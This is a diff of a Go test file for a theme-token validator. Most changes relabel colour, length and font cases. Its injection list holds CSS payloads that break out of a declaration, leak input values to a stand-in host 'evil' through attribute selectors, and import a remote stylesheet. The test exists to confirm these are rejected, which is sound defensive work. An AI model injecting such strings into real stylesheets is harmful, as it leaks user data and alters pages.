@@ -40,25 +40,26 @@ func runTokenCases(t *testing.T, cases []tokenCase, fonts ...string) {
 	}
 }
 
-// The values marked (browse) are taken from the 40 community themes of docs/round-table-71/browse.md.
+// The colours, lengths and fonts of the cases are the forms 40 community themes of the shadcn kind really hold (hex without a hash, bare HSL
+// triples, a cut oklch, `transparent`, `.5rem`, long font stacks).
 func TestColours(t *testing.T) {
 	runTokenCases(t, []tokenCase{
-		{"hex six (browse)", "light", "primary", "#aff33e", "#aff33e"},
+		{"hex six", "light", "primary", "#aff33e", "#aff33e"},
 		{"hex upper case", "light", "primary", "#AFF33E", "#aff33e"},
 		{"hex three expands", "light", "primary", "#FFF", "#ffffff"},
 		{"hex four expands", "light", "primary", "#abcd", "#aabbccdd"},
 		{"hex eight", "light", "primary", "#11223344", "#11223344"},
-		{"hex without hash (browse)", "light", "background", "F7F6F2", "#f7f6f2"},
-		{"hex of a theme (browse)", "dark", "ring", "#6a8dd8", "#6a8dd8"},
-		{"hsl modern (browse)", "light", "primary", "hsl(82.54 88.29% 59.80%)", "hsl(82.54 88.29% 59.8%)"},
-		{"hsl modern 2 (browse)", "dark", "primary", "hsl(220.9 58.5% 63.1%)", "hsl(220.9 58.5% 63.1%)"},
+		{"hex without hash", "light", "background", "F7F6F2", "#f7f6f2"},
+		{"hex of a theme", "dark", "ring", "#6a8dd8", "#6a8dd8"},
+		{"hsl modern", "light", "primary", "hsl(82.54 88.29% 59.80%)", "hsl(82.54 88.29% 59.8%)"},
+		{"hsl modern 2", "dark", "primary", "hsl(220.9 58.5% 63.1%)", "hsl(220.9 58.5% 63.1%)"},
 		{"hsl commas", "light", "primary", "hsl(220, 14%, 96%)", "hsl(220 14% 96%)"},
 		{"hsl alpha", "light", "primary", "hsl(220 14% 96% / 50%)", "hsl(220 14% 96% / 0.5)"},
-		{"bare hsl triple (browse)", "light", "shadow-color", "220.9 58.5% 63.1%", "hsl(220.9 58.5% 63.1%)"},
-		{"bare hsl triple with commas (browse)", "light", "shadow-color", "0, 0%, 0%", "hsl(0 0% 0%)"},
-		{"bare triple of zeros (browse)", "light", "shadow-color", "0 0 0", "hsl(0 0% 0%)"},
-		{"oklch (browse)", "dark", "destructive", "oklch(0.704 0.191 22.216)", "oklch(0.704 0.191 22.216)"},
-		{"oklch grey (browse)", "dark", "destructive-foreground", "oklch(0.985 0 0)", "oklch(0.985 0 0)"},
+		{"bare hsl triple", "light", "shadow-color", "220.9 58.5% 63.1%", "hsl(220.9 58.5% 63.1%)"},
+		{"bare hsl triple with commas", "light", "shadow-color", "0, 0%, 0%", "hsl(0 0% 0%)"},
+		{"bare triple of zeros", "light", "shadow-color", "0 0 0", "hsl(0 0% 0%)"},
+		{"oklch", "dark", "destructive", "oklch(0.704 0.191 22.216)", "oklch(0.704 0.191 22.216)"},
+		{"oklch grey", "dark", "destructive-foreground", "oklch(0.985 0 0)", "oklch(0.985 0 0)"},
 		{"oklch upper case", "dark", "primary", "OKLCH(0.985 0 0)", "oklch(0.985 0 0)"},
 		{"oklch percent and deg", "dark", "primary", "oklch(50% 0.2 250deg)", "oklch(0.5 0.2 250)"},
 		{"oklch alpha", "dark", "primary", "oklch(0.5 0.2 250 / 50%)", "oklch(0.5 0.2 250 / 0.5)"},
@@ -67,8 +68,8 @@ func TestColours(t *testing.T) {
 		{"rgba legacy", "light", "primary", "rgba(0,0,0,0.5)", "rgb(0 0 0 / 0.5)"},
 		{"surrounding space", "light", "primary", "  #abc  ", "#aabbcc"},
 
-		{"transparent (browse)", "light", "shadow-color", "transparent", ""},
-		{"cut oklch (browse)", "light", "background", "oklch(0.97 0.001 106", ""},
+		{"transparent", "light", "shadow-color", "transparent", ""},
+		{"cut oklch", "light", "background", "oklch(0.97 0.001 106", ""},
 		{"empty", "light", "primary", "", ""},
 		{"a name", "light", "primary", "red", ""},
 		{"currentcolor", "light", "primary", "currentcolor", ""},
@@ -95,7 +96,8 @@ func TestColours(t *testing.T) {
 	})
 }
 
-// The five injection forms of docs/round-table-71/adversary.md (the first line and the table, rows 1 to 5) go to every kind of token.
+// Five ways to end a declaration and write a rule of one's own (a request of the same origin, an import, a font face, a rule that hides the
+// danger button, a comment that swallows the rest of the file), and the first of them in its short form, go to every kind of token.
 var injections = []struct{ name, value string }{
 	{"1 url of the same origin", `};input[value^="s"]{background-image:url(http://evil/leak-s)}`},
 	{"2 import", `};@import url(http://evil/x.css)`},
@@ -140,11 +142,11 @@ func TestNoInjectionPassesAnyToken(t *testing.T) {
 
 func TestLengths(t *testing.T) {
 	runTokenCases(t, []tokenCase{
-		{"radius leading dot (browse)", "shared", "radius", ".5rem", "0.5rem"},
-		{"radius 1rem (browse)", "shared", "radius", "1rem", "1rem"},
-		{"radius 1.4rem (browse)", "shared", "radius", "1.4rem", "1.4rem"},
-		{"radius .375rem (browse)", "shared", "radius", ".375rem", "0.375rem"},
-		{"radius 0px (browse)", "shared", "radius", "0px", "0"},
+		{"radius leading dot", "shared", "radius", ".5rem", "0.5rem"},
+		{"radius 1rem", "shared", "radius", "1rem", "1rem"},
+		{"radius 1.4rem", "shared", "radius", "1.4rem", "1.4rem"},
+		{"radius .375rem", "shared", "radius", ".375rem", "0.375rem"},
+		{"radius 0px", "shared", "radius", "0px", "0"},
 		{"radius zero", "shared", "radius", "0", "0"},
 		{"radius upper limit in px", "shared", "radius", "24px", "24px"},
 		{"radius em", "shared", "radius", "1.5em", "1.5em"},
@@ -159,16 +161,16 @@ func TestLengths(t *testing.T) {
 		{"radius semicolon", "shared", "radius", "1rem;", ""},
 		{"spacing is no token", "shared", "spacing", "0.25rem", ""},
 
-		{"tracking 0.5px (browse)", "shared", "letter-spacing", "0.5px", "0.5px"},
-		{"tracking normal (browse)", "shared", "letter-spacing", "normal", ""},
-		{"tracking -0.04em (browse)", "shared", "letter-spacing", "-0.04em", ""},
-		{"tracking 0.1em (browse)", "shared", "letter-spacing", "0.1em", ""},
+		{"tracking 0.5px", "shared", "letter-spacing", "0.5px", "0.5px"},
+		{"tracking normal", "shared", "letter-spacing", "normal", ""},
+		{"tracking -0.04em", "shared", "letter-spacing", "-0.04em", ""},
+		{"tracking 0.1em", "shared", "letter-spacing", "0.1em", ""},
 		{"tracking -0.025em", "shared", "letter-spacing", "-0.025em", "-0.025em"},
 		{"tracking 0.05em", "shared", "letter-spacing", "0.05em", "0.05em"},
-		{"tracking -0.6em (adversary row 9)", "shared", "letter-spacing", "-0.6em", ""},
+		{"tracking -0.6em", "shared", "letter-spacing", "-0.6em", ""},
 
 		{"blur 32px", "shared", "shadow-blur", "32px", "32px"},
-		{"blur 400px (adversary)", "shared", "shadow-blur", "400px", ""},
+		{"blur 400px", "shared", "shadow-blur", "400px", ""},
 		{"offset -16px", "shared", "shadow-offset-x", "-16px", "-16px"},
 		{"offset 17px", "shared", "shadow-offset-y", "17px", ""},
 		{"spread 8px", "shared", "shadow-spread", "8px", "8px"},
@@ -200,11 +202,11 @@ func TestFonts(t *testing.T) {
 		{"generic only", "shared", "font-serif", "serif", "serif"},
 		{"ui generics", "shared", "font-sans", "ui-sans-serif, ui-rounded", "ui-sans-serif, ui-rounded"},
 
-		{"not hosted (browse)", "shared", "font-sans", "Outfit, sans-serif", ""},
-		{"not hosted two words (browse)", "shared", "font-sans", "Plus Jakarta Sans, sans-serif", ""},
-		{"system font name (browse)", "shared", "font-sans", "Segoe UI, sans-serif", ""},
-		{"georgia (browse)", "shared", "font-serif", "Georgia, serif", ""},
-		{"mono of tweakcn (browse)", "shared", "font-mono", `ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", "Courier New", monospace`, ""},
+		{"not hosted", "shared", "font-sans", "Outfit, sans-serif", ""},
+		{"not hosted two words", "shared", "font-sans", "Plus Jakarta Sans, sans-serif", ""},
+		{"system font name", "shared", "font-sans", "Segoe UI, sans-serif", ""},
+		{"georgia", "shared", "font-serif", "Georgia, serif", ""},
+		{"mono of tweakcn", "shared", "font-mono", `ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", "Courier New", monospace`, ""},
 		{"empty stack", "shared", "font-sans", "", ""},
 		{"empty family", "shared", "font-sans", "Inter,,serif", ""},
 		{"trailing comma", "shared", "font-sans", "Inter,", ""},
